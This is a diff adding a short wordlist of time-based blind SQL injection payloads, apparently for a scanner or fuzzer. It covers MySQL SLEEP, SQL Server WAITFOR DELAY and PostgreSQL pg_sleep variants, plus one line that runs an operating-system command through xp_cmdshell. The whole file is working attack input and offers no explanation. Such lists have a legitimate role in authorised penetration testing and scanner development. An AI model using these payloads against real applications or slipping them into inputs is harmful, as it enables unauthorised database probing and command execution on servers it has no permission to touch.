@@ -1,0 +1,14 @@
+# SQL Injection - Time-based payloads
+' AND SLEEP(3)--
+' AND SLEEP(5)--
+1 AND SLEEP(3)--
+'; WAITFOR DELAY '0:0:3'--
+'; WAITFOR DELAY '0:0:5'--
+1; EXEC xp_cmdshell('ping -n 3 127.0.0.1')--
+' OR SLEEP(3)--
+1' AND (SELECT * FROM (SELECT(SLEEP(3)))a)--
+'; SELECT SLEEP(3)--
+1 AND 1=(SELECT 1 FROM (SELECT SLEEP(3))a)--
+pg_sleep(3)
+1;SELECT PG_SLEEP(3)--
+' AND 1=1 AND SLEEP(3)--
